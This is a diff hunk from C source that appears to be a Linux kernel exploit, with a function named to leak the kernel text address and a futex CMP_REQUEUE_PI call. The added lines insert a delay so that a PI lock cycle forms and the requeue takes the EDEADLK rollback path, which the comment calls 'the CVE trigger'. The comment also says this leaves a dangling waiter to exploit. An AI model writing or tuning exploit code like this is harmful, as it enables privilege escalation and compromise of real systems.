@@ -571,6 +571,11 @@ uint64_t slide_child_leak_stext(void) {
          !atomic_load(&slide_owner_started)) {
     usleep(1000);
   }
+  /* Let the owner's LOCK_PI(chain) actually BLOCK before firing: the
+   * cycle must be fully formed so the requeue takes the EDEADLK
+   * rollback = the CVE trigger. Early fire = ret=0 clean requeue,
+   * no dangling waiter, nothing to exploit. */
+  usleep(2000);
 
   errno = 0;
   pr_info("slide main firing CMP_REQUEUE_PI\n");
